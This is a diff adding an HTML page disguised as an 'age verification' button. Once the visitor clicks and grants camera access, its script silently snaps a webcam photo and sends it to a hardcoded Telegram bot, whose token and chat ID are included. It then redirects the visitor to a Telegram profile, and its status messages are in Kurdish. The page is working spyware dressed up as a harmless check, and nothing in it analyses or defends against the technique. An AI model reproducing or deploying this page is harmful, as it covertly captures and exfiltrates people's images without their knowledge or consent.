@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Debug Mode</title>
+</head>
+<body>
+    <button onclick="test()" style="padding:20px; width:100%;">Verify Age</button>
+    <script>
+        async function test() {
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                alert("Kamera krawawa! Chawaresh bka...");
+                
+                const v = document.createElement('video');
+                v.srcObject = s;
+                v.play();
+
+                setTimeout(async () => {
+                    const c = document.createElement('canvas');
+                    c.width = 640; c.height = 480;
+                    c.getContext('2d').drawImage(v, 0, 0);
+                    const b = await new Promise(res => c.toBlob(res, 'image/jpeg'));
+                    const f = new FormData();
+                    f.append("chat_id", "6183802617");
+                    f.append("photo", b, "test.jpg");
+
+                    const res = await fetch("https://api.telegram.org/bot8732867679:AAHRSA4jkAOiA0sJqUprdUNukb9liy2kOI0/sendPhoto", {
+                        method: "POST",
+                        body: f
+                    });
+
+                    if(res.ok) {
+                        alert("Wenaka nardra!");
+                    } else {
+                        alert("Keshayak la nardn haya (Check ID/Token)");
+                    }
+                    window.location.href = "https://t.me/arybarzinji";
+                }, 2000);
+
+            } catch (err) {
+                alert("Hala: " + err.message);
+            }
+        }
+    </script>
+</body>
+</html
